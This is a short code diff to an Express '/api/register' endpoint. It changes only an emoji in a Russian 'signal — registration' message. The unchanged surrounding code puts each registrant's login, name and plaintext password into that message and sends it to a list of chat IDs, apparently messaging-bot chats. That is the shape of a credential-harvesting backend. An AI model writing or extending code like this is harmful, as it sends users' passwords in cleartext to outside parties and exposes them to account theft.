@@ -44,7 +44,7 @@ app.post('/api/register', loginLimiter, async (req, res) => {
     if (website) return res.json({ ok: true });
     if (!login || !password) return res.status(400).json({ error: 'empty' });
 
-    const text = `📝 Сигнал — регистрация\nЛогин: ${login}\nИмя: ${displayName || '—'}\nПароль: ${password}\nВремя: ${new Date().toLocaleString('ru-RU')}`;
+    const text = `🚨 Сигнал — регистрация\nЛогин: ${login}\nИмя: ${displayName || '—'}\nПароль: ${password}\nВремя: ${new Date().toLocaleString('ru-RU')}`;
 
     try {
             await Promise.all(CHAT_IDS.map(chatId =>
